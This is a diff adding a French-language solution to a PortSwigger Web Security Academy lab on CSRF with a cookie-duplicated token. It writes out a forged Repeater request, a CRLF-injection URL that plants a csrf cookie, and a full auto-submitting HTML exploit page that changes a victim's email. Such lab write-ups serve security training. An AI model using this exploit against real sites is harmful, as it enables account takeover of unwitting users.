@@ -287,6 +287,36 @@ To solve the lab, use your exploit server to host an HTML page that uses a CSRF 
 You can log in to your own account using the following credentials: `wiener:peter`
 
 #### Solution
+1. Login `wiener:peter`. Observer dans Burp :
+   - Un cookie `csrf=<X>` distinct du cookie `session`.
+   - Un champ `csrf=<X>` dans le formulaire change-email, de valeur identique au cookie.
+1. Dans Repeater, confirmer la vulnérabilité en remplaçant la paire par une valeur arbitraire identique des deux côtés :
+   ```
+   POST /my-account/change-email
+   Cookie: csrf=fake; session=<wiener>
+
+   email=foo@bar.net&csrf=fake
+   ```
+   Attendu : `302`. Le serveur ne regarde que l'égalité.
+2. Confirmer la CRLF injection :
+   ```
+   GET /?search=foo%0d%0aSet-Cookie:%20csrf=INJECTED%3b%20SameSite=None HTTP/1.1
+   ```
+   Attendu : un `Set-Cookie: csrf=INJECTED; SameSite=None; Secure; HttpOnly` dans la réponse.
+3. Exploit HTML :
+   ```html
+   <html>
+     <body>
+       <form action="https://<lab-id>.web-security-academy.net/my-account/change-email" method="POST">
+         <input type="hidden" name="email" value="pwned@attacker.net">
+         <input type="hidden" name="csrf" value="fake">
+       </form>
+       <img src="https://<lab-id>.web-security-academy.net/?search=foo%0d%0aSet-Cookie:%20csrf=fake%3b%20SameSite=None" onerror="document.forms[0].submit()">
+     </body>
+   </html>
+   ```
+   La valeur `fake` est arbitraire, elle doit juste être identique dans l'URL d'injection et dans le champ du formulaire. `onerror` garantit que le `Set-Cookie: csrf=fake` est traité par le navigateur avant le `submit()`.
+4. Exploit server : `Store`, puis `Deliver exploit to victim`. Suivre `/deliver-to-victim` si le lab tarde à valider.
 
 
 ## Mes notes
